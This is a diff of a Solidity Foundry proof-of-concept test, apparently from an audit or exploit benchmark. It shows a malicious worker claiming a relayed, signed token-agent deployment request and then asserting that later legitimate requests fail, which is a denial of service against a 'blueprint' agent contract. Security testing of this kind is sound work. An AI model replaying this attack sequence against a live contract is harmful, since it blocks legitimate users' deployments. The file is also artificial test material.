@@ -1,62 +1,88 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 
 contract Exploit_509_L10_r1 is ExhibitHarness {
+    bytes4 private constant CREATE_AGENT_WITH_TOKEN_WITH_SIG =
+        bytes4(keccak256("createAgentWithTokenWithSig(bytes32,string,address,string,address,bytes)"));
+
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+
+        address signer = vm.addr(0xA11CE);
+        mockToken.mint(signer, 1000e18);
+        vm.prank(signer);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
+    function _probeSignedRequest(
+        bytes32 projectId,
+        string memory base64Proposal,
+        string memory serverURL,
+        address relayer
+    ) private returns (bool) {
+        (bytes memory sig, ) = generateSignature(projectId, base64Proposal, serverURL);
+        bytes memory data = abi.encodeWithSelector(
+            CREATE_AGENT_WITH_TOKEN_WITH_SIG,
+            projectId,
+            base64Proposal,
+            address(0),
+            serverURL,
+            address(mockToken),
+            sig
+        );
+        vm.prank(relayer);
+        return _probe("signedTokenAgentRequest", address(blueprint), data);
+    }
+
+    function _createAttackRequest(
+        bytes32 projectId,
+        string memory base64Proposal,
+        string memory serverURL,
+        address relayer
+    ) private returns (bytes32 requestID) {
+        (bytes memory sig, ) = generateSignature(projectId, base64Proposal, serverURL);
+        vm.prank(relayer);
+        requestID = blueprint.createAgentWithTokenWithSig(
+            projectId,
+            base64Proposal,
+            address(0),
+            serverURL,
+            address(mockToken),
+            sig
+        );
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
+        _impact("cond_victim_signature", 1);
 
-        address worker = address(0xB0B);
-        address attacker = address(0xBAD);
+        _setupPayment();
+
+        address attacker = address(0xA77AC);
         _attacker(attacker);
 
-        // Setup NFT + whitelist for signed agent creation
-        MockERC721 nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        uint256 pk = 0xA11CE;
-        address signer = vm.addr(pk);
-        nft.mint(signer, 1);
-        blueprint.addWhitelistAddress(signer);
+        string memory base64Proposal = "base64Proposal";
+        string memory serverURL = "app.crestal.network";
+        address relayer = address(0xB0B);
 
-        // Request A: normal deployment request, intended worker picks up (probe before)
-        bytes32 projA = keccak256("projA");
-        bytes32 reqA = blueprint.createProjectIDAndDeploymentRequest(projA, "proposalA", "serverA");
-        vm.prank(worker);
-        bool okBefore = _probe(
-            "submitDeploymentRequest",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projA, reqA)
-        );
-        assertTrue(okBefore, "legit pickup before attack failed");
+        // Legitimate signed token-agent request must succeed before the attack.
+        bytes32 projectBefore = keccak256("projectBefore");
+        bool okBefore = _probeSignedRequest(projectBefore, base64Proposal, serverURL, relayer);
+        assertTrue(okBefore, "before probe failed");
 
-        // Request B: whitelisted user signs, relayer submits
-        bytes32 projB = keccak256("projB");
-        string memory propB = "proposalB";
-        string memory srvB = "serverB";
-        bytes32 digest = blueprint.getRequestDeploymentDigest(projB, propB, srvB);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
-        address relayer = address(0xCAFE);
-        vm.prank(relayer);
-        bytes32 reqB = blueprint.createAgentWithWhitelistUsersWithSig(projB, propB, address(0), srvB, 1, sig);
+        // Relayer submits a signed token-agent request; malicious worker picks it up.
+        bytes32 projectAttack = keccak256("projectAttack");
+        bytes32 requestID = _createAttackRequest(projectAttack, base64Proposal, serverURL, relayer);
 
-        // Malicious worker front-runs and picks up request B
         vm.prank(attacker);
-        blueprint.submitDeploymentRequest(projB, reqB);
+        blueprint.submitDeploymentRequest(projectAttack, requestID);
 
-        // Intended worker can no longer pick up request B (probe after)
-        vm.prank(worker);
-        bool okAfter = _probe(
-            "submitDeploymentRequest",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projB, reqB)
-        );
-        assertFalse(okAfter, "intended worker pickup should be blocked");
-
-        // Confirm stuck state: attacker recorded as worker
-        (, address dw) = blueprint.requestDeploymentStatus(reqB);
-        assertEq(dw, attacker, "attacker not recorded as worker");
+        // Fresh legitimate signed token-agent request after the worker withholds proof.
+        bytes32 projectAfter = keccak256("projectAfter");
+        bool okAfter = _probeSignedRequest(projectAfter, base64Proposal, serverURL, relayer);
+        assertFalse(okAfter, "DoS did not occur: fresh signed token-agent request still succeeds");
     }
 }
